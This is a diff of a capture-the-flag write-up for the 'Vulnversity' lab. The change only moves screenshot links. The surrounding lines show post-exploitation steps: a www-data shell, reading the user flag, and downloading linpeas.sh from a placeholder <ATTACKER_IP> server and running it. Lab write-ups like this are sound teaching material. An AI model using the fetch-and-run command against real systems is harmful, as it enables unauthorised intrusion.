@@ -195,7 +195,7 @@ id
 
 The initial context is the Apache web-server account, `www-data`.
 
-![Vulnversity walkthrough evidence 07](assets/vulnversity-stage-07.png)
+
 
 ### 8. Upgrade the Shell and Retrieve the User Flag
 
@@ -214,10 +214,10 @@ cd /home/bill
 ls -la
 cat user.txt
 ```
-
+![Vulnversity walkthrough evidence 07](assets/vulnversity-stage-07.png)
 The report confirms that the user flag is located in `/home/bill/user.txt`. The flag value is intentionally omitted from this public write-up.
 
-![Vulnversity walkthrough evidence 08](assets/vulnversity-stage-08.png)
+
 
 ### 9. Transfer LinPEAS to the Target
 
@@ -237,7 +237,7 @@ wget http://<ATTACKER_IP>:8000/linpeas.sh
 chmod +x linpeas.sh
 ./linpeas.sh
 ```
-
+![Vulnversity walkthrough evidence 08](assets/vulnversity-stage-08.png)
 Use the attacker's reachable lab VPN address in place of `<ATTACKER_IP>`. The original report shows a failed transfer attempt followed by a successful download; verify the HTTP server is reachable and the URL is correct if the first attempt fails.
 
 ![Vulnversity walkthrough evidence 09](assets/vulnversity-stage-09.png)
